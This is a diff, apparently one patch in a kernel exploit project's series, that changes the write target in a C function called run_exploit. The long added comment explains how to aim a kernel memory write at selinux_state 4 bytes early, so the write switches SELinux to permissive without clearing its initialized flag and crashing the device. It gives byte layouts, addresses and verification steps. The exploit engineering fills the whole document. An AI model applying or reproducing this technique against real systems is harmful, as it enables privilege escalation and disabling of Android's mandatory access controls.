@@ -1,0 +1,46 @@
+--- a/src/core/main.c
++++ b/src/core/main.c
+@@ -5307,7 +5307,42 @@ int run_exploit(int argc, char **argv) {
+      * about, the run survives, so a crash on the real target means the crash is
+      * a *consequence of the store* rather than of the prio-chain walk; with the
+      * scratch target the run also prints how far the walk got. */
+-    uintptr_t w1_target = data_addr(SELINUX_ENFORCING);
++    /* W1 TARGET IS SHIFTED BY -4 (patch 0015).
++     *
++     * The store lands 8 bytes wide at the target, and the mcast arm writes
++     * `target - 8` (the erased node's __rb_parent_color), not the prepared
++     * page value.  With target = selinux_state = 0xffffff8002d240f8 that
++     * means the bytes written are
++     *     f0 40 d2 02 80 ff ff ff
++     * i.e. enforcing=f0 (bit0=0, good), checkreqprot=40, initialized=d2.
++     * 0xd2 is EVEN, and selinux_initialized() is a bit-0 test, so the
++     * policy gate is switched OFF on every single W1.  Measured
++     * 2026-10-23: property_service then refuses every write (getpidcon()
++     * cannot resolve the caller), system_server dies on its brightness
++     * prop, zygote exits by design, and init can neither restart the
++     * framework nor act on sys.powerctl -- the device needs a physical
++     * power cycle.  See work/diag-2026-10-23/DIAGNOSIS.md.
++     *
++     * Shifting the target by -4 moves the same 8-byte window to cover
++     * selinux_state-4 .. selinux_state+3.  The word written becomes
++     *     ec 40 d2 02 80 ff ff ff
++     * so offset +0 <- 0x80 (enforcing bit0 = 0, still permissive),
++     *    offset +1 <- 0xff (checkreqprot, upstream's restore clears it),
++     *    offset +2 <- 0xff (initialized bit0 = 1  <-- the whole point),
++     *    offset +3 <- 0xff (policycap[0]).
++     * The four bytes below selinux_state are linker padding (verified in
++     * vmlinux.elf: they read 00 00 00 00, and llvm-nm -n shows no symbol
++     * between 0xffffffc00ad23c00 and selinux_state), so nothing live is
++     * clobbered.
++     *
++     * This also holds if the landed word is the prepared page value
++     * (base+0x100) instead of target-8: its bytes 4..7 are 80 ff ff ff as
++     * well (every direct-map address is 0xffffff80...), so offset +0 and
++     * +2 come out the same.  The shift is correct under both models.
++     *
++     * Revert: set this back to data_addr(SELINUX_ENFORCING) and rebuild.
++     * Gate: llvm-objdump -d --disassemble-symbols=run_exploit | grep 'sub sp'. */
++    uintptr_t w1_target = data_addr(SELINUX_ENFORCING) - 4;
+     {
+       const char *e = getenv("GHOSTLOCK_W1_TARGET");
+       if (e && *e) {
